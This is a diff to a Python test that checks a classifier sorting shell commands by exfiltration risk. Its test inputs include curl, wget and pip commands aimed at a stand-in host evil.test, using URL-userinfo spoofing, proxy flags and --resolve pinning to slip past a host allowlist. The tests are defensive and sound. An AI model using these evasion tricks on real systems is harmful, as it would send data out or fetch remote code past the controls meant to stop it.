@@ -202,6 +202,11 @@ def test_ask_lists():
     assert A.exfil_category("network tool", "curl https://x.example.org", ["example.org"]) == A.EXFIL_KNOWN
     assert A.exfil_category("network tool", "curl https://example.org.evil.test", ["example.org"]) == A.EXFIL_UNKNOWN
     assert A.exfil_category("inline interpreter code", "python3 -c 'x'", []) == A.EXFIL_UNKNOWN
+    assert A.exfil_category("network tool", "curl https://github.com@evil.test/x", []) == A.EXFIL_UNKNOWN
+    assert A.exfil_category("network tool", "curl -x http://evil.test:8080 https://github.com", []) == A.EXFIL_UNKNOWN
+    assert A.exfil_category("network tool", "wget -e use_proxy=yes https://github.com", []) == A.EXFIL_UNKNOWN
+    assert A.exfil_category("network tool", "curl --resolve github.com:443:203.0.113.9 https://github.com",
+                            []) == A.EXFIL_UNKNOWN
     assert A.exfil_category("package install", "pip install x", []) == A.EXFIL_KNOWN
     assert A.exfil_category("package install", "pip install https://evil.test/x.whl", []) == A.EXFIL_UNKNOWN
 
